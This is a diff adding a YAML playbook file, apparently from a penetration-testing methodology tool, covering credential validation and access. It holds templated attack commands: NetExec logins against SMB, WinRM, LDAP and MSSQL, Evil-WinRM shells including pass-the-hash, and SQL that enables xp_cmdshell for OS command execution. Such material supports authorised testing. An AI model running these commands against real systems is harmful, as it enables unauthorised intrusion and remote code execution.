@@ -1,0 +1,96 @@
+id: phase-04-cred-mgmt
+title: Credential Management
+kind: methodology
+description: Systematically validate discovered credentials against SMB, WinRM, RDP, WMI, MSSQL, SSH, and LDAP to determine access levels.
+order: 4
+techniques:
+  - id: cred-mgmt-validate
+    title: Systematic Credential Validation
+    phase: credentials
+    triggers:
+      requiresCreds: true
+    commands:
+      - title: Validate against SMB
+        cmd: nxc smb {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'
+        note: Test SMB authentication (checks for Pwn3d! indicating local administrator privileges).
+      - title: Validate against WinRM
+        cmd: nxc winrm {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'
+        note: Check if user is a member of Remote Management Users or Administrators.
+      - title: Validate against LDAP
+        cmd: nxc ldap {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'
+        note: Verify domain user authentication against Active Directory LDAP.
+      - title: Validate against MSSQL
+        cmd: nxc mssql {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d {{DOMAIN|corp.local}}
+        note: Test Windows integrated authentication to SQL Server database.
+    produces:
+      - type: local-admin-access
+        title: Local Administrator Rights Confirmed
+      - type: winrm-access
+        title: Interactive WinRM Access Confirmed
+    edges:
+      - type: leadsTo
+        target: cred-mgmt-winrm
+        note: Spawn interactive remote shell if WinRM is valid
+      - type: leadsTo
+        target: ad-enum-bloodhound
+        note: Collect domain graph data using validated domain account
+    priority: high
+    prerequisites:
+      - At least one candidate username + password or NTLM hash
+    purpose: Determine where discovered credentials work, whether the account has administrative rights (Pwn3d!), and whether Pass-The-Hash is permitted.
+    whatToLookFor:
+      - '[+] (Success) vs [-] (Logon failure)'
+      - (Pwn3d!) badge indicating Local Administrator or Administrator group membership
+  - id: cred-mgmt-winrm
+    title: WinRM Interactive Shell Access
+    phase: credentials
+    triggers:
+      ports:
+        - 5985
+        - 5986
+      requiresCreds: true
+    commands:
+      - title: Evil-WinRM Password Login
+        cmd: evil-winrm -i {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'
+        note: Connect to WinRM endpoint with plaintext password.
+      - title: Evil-WinRM Pass-The-Hash Login
+        cmd: evil-winrm -i {{TARGET}} -u '{{USERNAME}}' -H '{{HASH}}'
+        note: Connect using NTLM hash without knowing plaintext password.
+    produces:
+      - type: shell-obtained
+        title: Interactive Shell Established
+    edges:
+      - type: leadsTo
+        target: win-foot-whoami
+        note: Perform initial host triage upon obtaining shell
+    priority: high
+    prerequisites:
+      - WinRM authentication confirmed valid for user
+    purpose: Establish fully interactive PowerShell remote session on target using Evil-WinRM.
+    whatToLookFor:
+      - '*Evil-WinRM* PS C:\Users\... prompt established'
+  - id: cred-mgmt-mssql
+    title: MSSQL Remote Code Execution (xp_cmdshell)
+    phase: credentials
+    triggers:
+      ports:
+        - 1433
+      requiresCreds: true
+    commands:
+      - title: Connect with impacket-mssqlclient
+        cmd: impacket-mssqlclient {{DOMAIN|}}{{DOMAIN|\}}{{USERNAME}}:'{{PASSWORD}}'@{{TARGET}} -windows-auth
+        note: Interactive SQL query shell with automatic command execution support.
+      - title: Enable & Execute xp_cmdshell
+        cmd: EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami';
+        note: Enable xp_cmdshell procedure and test command execution.
+    edges:
+      - type: leadsTo
+        target: win-privesc-tokens
+        note: Service accounts running MSSQL almost always possess SeImpersonatePrivilege
+    priority: high
+    prerequisites:
+      - MSSQL credentials confirmed
+    purpose: Connect to MSSQL database and execute OS commands via sp_configure xp_cmdshell.
+    whatToLookFor:
+      - 'Output: nt service\mssql$..., nt authority\system, or domain service account'
+triggers: {}
